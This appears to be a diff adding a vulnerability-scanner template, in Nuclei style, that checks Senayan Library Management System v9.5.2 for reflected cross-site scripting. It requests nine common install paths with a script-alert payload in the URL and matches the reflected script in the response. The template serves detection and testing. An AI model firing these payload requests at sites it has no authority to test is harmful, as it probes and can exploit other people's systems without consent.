@@ -1,0 +1,38 @@
+id: slims-9-xss-index
+info:
+  name: Senayan Library Management System v9.5.2 (Bulian) - Cross-Site Scripting
+  severity: medium
+  tags:
+  - senayan
+  - xss
+  - slims
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php/%22--%3E<script>alert(document.domain)</script>/index.php'
+  - '{{BaseURL}}/perpustakaan/index.php/%22--%3E<script>alert(document.domain)</script>/index.php'
+  - '{{BaseURL}}/slims/index.php/%22--%3E<script>alert(document.domain)</script>/index.php'
+  - '{{BaseURL}}/perpustakaan/slims/index.php/%22--%3E<script>alert(document.domain)</script>/index.php'
+  - '{{BaseURL}}/e-library/index.php/%22--%3E<script>alert(document.domain)</script>/index.php'
+  - '{{BaseURL}}/perpus/index.php/%22--%3E<script>alert(document.domain)</script>/index.php'
+  - '{{BaseURL}}/digilib/index.php/%22--%3E<script>alert(document.domain)</script>/index.php'
+  - '{{BaseURL}}/bulian/index.php/%22--%3E<script>alert(document.domain)</script>/index.php'
+  - '{{BaseURL}}/library/index.php/%22--%3E<script>alert(document.domain)</script>/index.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - SLiMS
+    - name="author
+  - type: word
+    part: all
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
